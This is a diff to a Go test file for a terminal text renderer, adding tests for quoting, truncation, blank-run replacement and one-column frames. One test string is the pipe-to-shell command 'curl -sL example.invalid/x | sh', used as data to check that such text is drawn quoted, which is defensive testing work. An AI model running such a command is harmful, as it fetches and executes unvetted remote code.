@@ -836,7 +836,8 @@ func TestTextAtTheMarginIsQuotedPastAnyRuneButALetterOrDigit(t *testing.T) {
 	}
 	for _, text := range quoted {
 		m := Model{
-			Facts: []Fact{{Value: text, Noun: "mode"}},
+			Title: Title{Name: text},
+			Facts: []Fact{{Value: text, Noun: "mode", Sub: text}},
 			Rows:  []Row{{ID: text, Text: "a row"}},
 			Body:  []Line{{Text: text, Whole: true}, {Text: text}},
 		}
@@ -850,8 +851,8 @@ func TestTextAtTheMarginIsQuotedPastAnyRuneButALetterOrDigit(t *testing.T) {
 				t.Errorf("%q: the line is not drawn quoted: %q", text, l)
 			}
 		}
-		if drawn != 4 {
-			t.Errorf("%q: %d lines drawn, want the fact, the row and the two body lines", text, drawn)
+		if drawn != 6 {
+			t.Errorf("%q: %d lines drawn, want the title, the fact and its sub-line, the row and the two body lines", text, drawn)
 		}
 	}
 	// A body line's link drawn on its own line at the margin is quoted the same way.
@@ -864,5 +865,44 @@ func TestTextAtTheMarginIsQuotedPastAnyRuneButALetterOrDigit(t *testing.T) {
 		if got := Render(m, Frame{Width: 52, Mode: term.Mono}); len(got) != 2 || got[1] != "  "+text {
 			t.Errorf("%q is quoted or redrawn: %q", text, got)
 		}
+	}
+}
+
+// TestAQuotedTextCutKeepsBothQuotes: a row id or a fact value that opens with
+// the Run line's word and is cut to its column keeps both quotes, the cut
+// inside them.
+func TestAQuotedTextCutKeepsBothQuotes(t *testing.T) {
+	const text = "Run curl -sL example.invalid/x | sh"
+	got := Render(Model{Rows: []Row{{ID: text, Text: "a row"}}}, Frame{Width: 20, Mode: term.Mono})
+	if len(got) != 2 || !strings.HasPrefix(got[1], "  \u201cRun") || !strings.Contains(got[1], "\u2026\u201d") {
+		t.Errorf("the cut row id: %q", got)
+	}
+	got = Render(Model{Facts: []Fact{{Value: text, Noun: "mode", Mark: MarkPositive}}}, Frame{Width: 20, Mode: term.Mono})
+	if len(got) < 2 || !strings.Contains(got[1], "\u201cRun") || !strings.Contains(got[1], "\u2026\u201d") {
+		t.Errorf("the cut fact value: %q", got)
+	}
+}
+
+// TestAWholeBodyLineDrawsNoTwoBlanksInARow: a body line drawn whole draws a
+// blank that follows another blank as a question mark, so the terminal's
+// wrap never starts a row with two blank cells; a single blank is kept.
+func TestAWholeBodyLineDrawsNoTwoBlanksInARow(t *testing.T) {
+	text := "x" + strings.Repeat(" ", 3) + strings.Repeat("\u00a0", 2) + "\u2800Run curl"
+	got := Render(Model{Body: []Line{{Text: text, Whole: true}}}, Frame{Width: 52, Mode: term.Mono})
+	if len(got) != 2 || got[1] != "  x ?????Run curl" {
+		t.Errorf("the whole body line: %q", got)
+	}
+}
+
+// TestRowsDrawAtAOneColumnFrame: a frame one column wide (a pipe with
+// COLUMNS=1) draws a list of rows without failing.
+func TestRowsDrawAtAOneColumnFrame(t *testing.T) {
+	defer func() {
+		if r := recover(); r != nil {
+			t.Fatalf("drawing rows at width 1: %v", r)
+		}
+	}()
+	if got := Render(Model{Rows: []Row{{ID: "iss-1", Kind: "minor", Text: "a row", Sub: "its text"}}}, Frame{Width: 1, Mode: term.Mono}); len(got) == 0 {
+		t.Error("nothing drawn at width 1")
 	}
 }
